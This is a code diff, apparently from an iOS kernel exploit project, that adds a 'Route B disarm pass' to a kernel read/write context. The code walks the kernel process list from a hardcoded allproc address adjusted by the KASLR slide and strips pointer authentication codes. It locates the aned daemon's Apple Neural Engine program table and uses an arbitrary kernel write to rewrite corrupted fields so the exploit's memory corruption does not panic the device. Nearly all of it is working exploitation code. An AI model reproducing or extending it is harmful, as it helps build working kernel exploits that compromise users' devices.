@@ -438,6 +438,13 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                          code:84 error:error];
     }
 
+    // Route B disarm pass P1 (beta63): everything loaded so far -- carrier
+    // prep, template loads, the freeze loads -- has baked its slot target
+    // into its program resource. Walk the ANE program table and rewrite the
+    // baked fields before the ~28-31 s teardown fuse runs. Recon-only on
+    // failure; the session must not die with the walk.
+    [self krwRouteBDisarmPassWithTag:@"P1"];
+
     // Socket setup and the demo share this temporary ANE read implementation.
     // Switch the complete function pair once. Session teardown restores the
     // carrier that initialization selected, including an active socket.
@@ -1107,6 +1114,282 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
 
     memset(&_bulk, 0, sizeof(_bulk));
     return YES;
+}
+
+@end
+
+#pragma mark - Route B: ANE program-table walk + disarm (beta63)
+
+// The family-B bomb: aned's idle-timeout teardown walks the ANE program
+// table, and each orphan program's resource carries a slot target baked at
+// LOAD time (the SMEAR window's base+0x258 in the probe session). Teardown
+// kfree's/derefs that baked field -> panic #18-#24. The disarm route:
+//
+//   allproc(24B156 link VA) -> p_list walk -> p_comm=="aned"
+//     -> proc.task (PAC'd, XNU-stable offset 0x10)
+//     -> scan task fields for an ANEClientHintsUserClient (stored vptr
+//        PAC(0x8024208)) among the io-table entries
+//     -> uc+0x80 -> hints -> hints+0x80 -> container (program table)
+//     -> slots@+0x00, mask@+0x08 -> nodes -> program resources
+//        (stored vptr PAC(0x801f328))
+//     -> scan each resource for the baked slot field (a qword inside the
+//        SMEAR window VA band) -> rewrite it to the resource's own VA
+//        (per-program distinct kfree target).
+//
+// Landmarks: kext RE rounds 1-3 (docs/kext-trace-session23.md), allproc
+// derived by string-signature matching (tools/symbolication/
+// allproc_twin_scan.py). Log-first: every discovery line is emitted; the
+// repair pass is budget-capped so a long table can't outrun the bomb fuse.
+
+@implementation KRWContext (RouteB)
+
+static const uint64_t kRouteBAllprocLinkVA   = 0xfffffe000b6fc600ULL;
+static const size_t   kRouteBProcListOff     = 0x00;
+static const size_t   kRouteBProcTaskOff     = 0x10;  /* PAC'd, XNU-stable */
+static const size_t   kRouteBProcCommOff     = 0x34;
+static const uint64_t kRouteBVtableHintsUC   = 0x8024208ULL; /* ANEClientHintsUserClient stored */
+static const uint64_t kRouteBVtableHints     = 0x8023c18ULL; /* ANEClientHints stored */
+static const uint64_t kRouteBVtableResource  = 0x801f328ULL; /* OSValueObject<ANEProgramResource*> stored */
+static const size_t   kRouteBResScanEnd      = 0x80;    /* resource field scan window */
+static const NSUInteger kRouteBMaxNodes      = 2500;
+static const NSUInteger kRouteBMaxRepairs    = 64;
+static const NSTimeInterval kRouteBPassBudgetSeconds = 22.0;
+
+static uint64_t RouteBStripPAC(uint64_t value) {
+    uint64_t low = value & 0x0000ffffffffffffULL;
+    if (low & (1ULL << 47)) low |= 0xffff000000000000ULL;
+    return low;
+}
+
+static BOOL RouteBIsKernelVA(uint64_t value) {
+    return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL &&
+           (value & 0x0000ffffffffffffULL) != 0;
+}
+
+static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
+    return (storedVptr & 0x0000ffffffffffffULL) == expected;
+}
+
+- (BOOL)routeBReadQword:(uint64_t)address value:(uint64_t *)out {
+    uint64_t word = 0;
+    if (![self readAtAddress:address output:&word size:sizeof(word)
+                       error:NULL]) {
+        return NO;
+    }
+    *out = word;
+    return YES;
+}
+
+- (uint64_t)routeBReadStrip:(uint64_t)address {
+    uint64_t word = 0;
+    if (![self routeBReadQword:address value:&word]) return 0;
+    return RouteBStripPAC(word);
+}
+
+- (void)krwRouteBDisarmPassWithTag:(NSString *)tag {
+    if (_target.hwxCPUSubtype != 5) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ skip (subtype %u)", tag, _target.hwxCPUSubtype]];
+        return;
+    }
+    uint64_t passStart = mach_absolute_time();
+    uint64_t slideVA = self.slide + (kRouteBAllprocLinkVA - 0xfffffe000700c000ULL);
+    [self emit:[NSString stringWithFormat:
+        @"ROUTE-B %@ start slide=%@ allproc=%@", tag,
+        KRWHex64(self.slide), KRWHex64(slideVA)]];
+
+    // 1. allproc walk -> aned.
+    uint64_t head = slideVA;
+    uint64_t entry = [self routeBReadStrip:head + kRouteBProcListOff];
+    NSUInteger procCount = 0;
+    uint64_t anedProc = 0;
+    while (entry && entry != head && procCount < 4096) {
+        char comm[17] = {0};
+        if ([self readAtAddress:entry + kRouteBProcCommOff output:comm
+                           size:16 error:NULL] &&
+            memcmp(comm, "aned", 4) == 0) {
+            anedProc = entry;
+            break;
+        }
+        uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
+        if (next == entry) break;
+        entry = next;
+        procCount += 1;
+    }
+    if (!anedProc) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ FAIL no aned after %lu procs", tag,
+            (unsigned long)procCount]];
+        return;
+    }
+    [self emit:[NSString stringWithFormat:
+        @"ROUTE-B %@ aned proc=%@ after %lu", tag, KRWHex64(anedProc),
+        (unsigned long)procCount]];
+
+    // 2. task (PAC-signed at 0x10).
+    uint64_t task = [self routeBReadStrip:anedProc + kRouteBProcTaskOff];
+    if (!RouteBIsKernelVA(task)) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ FAIL task read %@ not canonical", tag,
+            KRWHex64(task)]];
+        return;
+    }
+    [self emit:[NSString stringWithFormat:@"ROUTE-B %@ task=%@",
+        tag, KRWHex64(task)]];
+
+    // 3. io-table scan: task+0x00..0x200; for each canonical kernel
+    //    pointer P, check P and P+0x18 for the ANE user-client vptr.
+    uint64_t uc = 0;
+    NSUInteger taskOff = 0, objOff = 0;
+    for (NSUInteger off = 0; off <= 0x200 && !uc; off += 8) {
+        uint64_t ptr = [self routeBReadStrip:task + off];
+        if (!RouteBIsKernelVA(ptr)) continue;
+        uint64_t v0 = 0, v18 = 0;
+        [self routeBReadQword:ptr value:&v0];
+        [self routeBReadQword:ptr + 0x18 value:&v18];
+        if (RouteBVtableHit(v0, kRouteBVtableHintsUC) ||
+            RouteBVtableHit(v0, kRouteBVtableHints)) {
+            uc = ptr; taskOff = off; objOff = 0;
+        } else if (RouteBVtableHit(v18, kRouteBVtableHintsUC) ||
+                   RouteBVtableHit(v18, kRouteBVtableHints)) {
+            uc = ptr; taskOff = off; objOff = 0x18;
+        }
+        if (uc) break;
+    }
+    if (!uc) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ FAIL no ANE user client in task+0..0x200", tag]];
+        return;
+    }
+    [self emit:[NSString stringWithFormat:
+        @"ROUTE-B %@ uc=%@ via task+0x%02zx (obj@+0x%02zx)", tag,
+        KRWHex64(uc), taskOff, objOff]];
+
+    // 4. hints chain: uc+0x80 -> hints -> +0x80 -> container.
+    uint64_t hints = [self routeBReadStrip:uc + 0x80];
+    uint64_t container = hints ? [self routeBReadStrip:hints + 0x80] : 0;
+    if (!RouteBIsKernelVA(hints) || !RouteBIsKernelVA(container)) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ FAIL hints chain hints=%@ container=%@", tag,
+            KRWHex64(hints), KRWHex64(container)]];
+        return;
+    }
+    uint64_t slots = [self routeBReadStrip:container + 0x00];
+    uint64_t maskRaw = 0;
+    [self routeBReadQword:container + 0x08 value:&maskRaw];
+    uint64_t mask = maskRaw & 0xffffffffULL;
+    [self emit:[NSString stringWithFormat:
+        @"ROUTE-B %@ hints=%@ container=%@ slots=%@ mask=%llu", tag,
+        KRWHex64(hints), KRWHex64(container), KRWHex64(slots),
+        (unsigned long long)mask]];
+    if (!RouteBIsKernelVA(slots) || mask == 0 || mask > 0xfffff) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ FAIL container shape slots=%@ mask=%llu", tag,
+            KRWHex64(slots), (unsigned long long)mask]];
+        return;
+    }
+
+    // 5. node walk. Slots are node pointers (may chain via +0x00 on
+    //    collision -- followed one level).
+    const size_t resourceOffsets[] = {0x08, 0x10, 0x20, 0x28, 0x30};
+    NSUInteger nodeCount = 0, resCount = 0, bandHits = 0, repairs = 0;
+    NSUInteger resOffHit[6] = {0};  // index 5 = "other"
+    uint64_t firstBaked = 0;
+    NSUInteger firstBakedOff = 0;
+    uint64_t windowLo = self.slide + (0xfffffe000b887000ULL - 0xfffffe000700c000ULL);
+    uint64_t windowHi = self.slide + (0xfffffe000b888000ULL - 0xfffffe000700c000ULL);
+    for (uint64_t slot = 0; slot <= mask; slot += 1) {
+        uint64_t node = [self routeBReadStrip:slots + slot * 8];
+        if (!node) continue;
+        for (NSUInteger level = 0; level < 2 && node; level += 1) {
+            nodeCount += 1;
+            uint64_t handle = 0;
+            [self routeBReadQword:node + 0x18 value:&handle];
+            uint64_t resource = 0;
+            NSUInteger resOff = 0;
+            for (size_t i = 0; i < sizeof(resourceOffsets) / sizeof(resourceOffsets[0]); i += 1) {
+                uint64_t cand = [self routeBReadStrip:node + resourceOffsets[i]];
+                if (!RouteBIsKernelVA(cand)) continue;
+                uint64_t vptr = 0;
+                [self routeBReadQword:cand value:&vptr];
+                if (RouteBVtableHit(vptr, kRouteBVtableResource)) {
+                    resource = cand; resOff = resourceOffsets[i];
+                    break;
+                }
+            }
+            if (resCount < 3) {
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ node#%lu slot=%llu handle=%@ res=%@ off=0x%02zx",
+                    tag, (unsigned long)nodeCount,
+                    (unsigned long long)slot, KRWHex64(handle),
+                    KRWHex64(resource), resOff]];
+            }
+            if (resource) {
+                resCount += 1;
+                resOffHit[resOff == 0x08 ? 0 : resOff == 0x10 ? 1 :
+                         resOff == 0x20 ? 2 : resOff == 0x28 ? 3 : 5] += 1;
+                // Scan the resource for the baked slot field.
+                for (size_t off = 0; off < kRouteBResScanEnd; off += 8) {
+                    uint64_t word = 0;
+                    [self routeBReadQword:resource + off value:&word];
+                    uint64_t stripped = RouteBStripPAC(word);
+                    if (stripped >= windowLo && stripped <= windowHi) {
+                        bandHits += 1;
+                        if (!firstBaked) {
+                            firstBaked = word; firstBakedOff = off;
+                        }
+                        if (repairs < kRouteBMaxRepairs &&
+                            BulkElapsedMilliseconds(passStart) <
+                                (NSUInteger)(kRouteBPassBudgetSeconds * 1000.0)) {
+                            NSError *werr = nil;
+                            if ([self write64ExactAtAddress:resource + off
+                                                      value:resource
+                                                      error:&werr]) {
+                                repairs += 1;
+                                [self emit:[NSString stringWithFormat:
+                                    @"ROUTE-B %@ REPAIR res=%@ +0x%02zx "
+                                    "%@ -> res (n=%lu)", tag,
+                                    KRWHex64(resource), off,
+                                    KRWHex64(word),
+                                    (unsigned long)repairs]];
+                            } else {
+                                [self emit:[NSString stringWithFormat:
+                                    @"ROUTE-B %@ REPAIR-FAIL res=%@ +0x%02zx: %@",
+                                    tag, KRWHex64(resource), off,
+                                    werr.localizedDescription ?: @"?"]];
+                            }
+                        }
+                    }
+                }
+            }
+            // Collision chain (if any).
+            node = level == 0 ? [self routeBReadStrip:node + 0x00] : 0;
+        }
+        if (nodeCount >= kRouteBMaxNodes) break;
+        if (BulkElapsedMilliseconds(passStart) >
+            (NSUInteger)(kRouteBPassBudgetSeconds * 1000.0)) {
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ budget exhausted at node#%lu", tag,
+                (unsigned long)nodeCount]];
+            break;
+        }
+        if ((nodeCount & 63) == 0 && nodeCount) {
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ progress nodes=%lu res=%lu band=%lu rep=%lu",
+                tag, (unsigned long)nodeCount, (unsigned long)resCount,
+                (unsigned long)bandHits, (unsigned long)repairs]];
+        }
+    }
+    [self emit:[NSString stringWithFormat:
+        @"ROUTE-B %@ DONE nodes=%lu res=%lu band=%lu repairs=%lu "
+        "resOff={08:%lu,10:%lu,20:%lu,28:%lu,other:%lu} firstBaked=%@ "
+        "firstBakedOff=0x%02zx",
+        tag, (unsigned long)nodeCount, (unsigned long)resCount,
+        (unsigned long)bandHits, (unsigned long)repairs,
+        (unsigned long)resOffHit[0], (unsigned long)resOffHit[1],
+        (unsigned long)resOffHit[2], (unsigned long)resOffHit[3],
+        (unsigned long)resOffHit[5], KRWHex64(firstBaked),
+        (unsigned long)firstBakedOff]];
 }
 
 @end
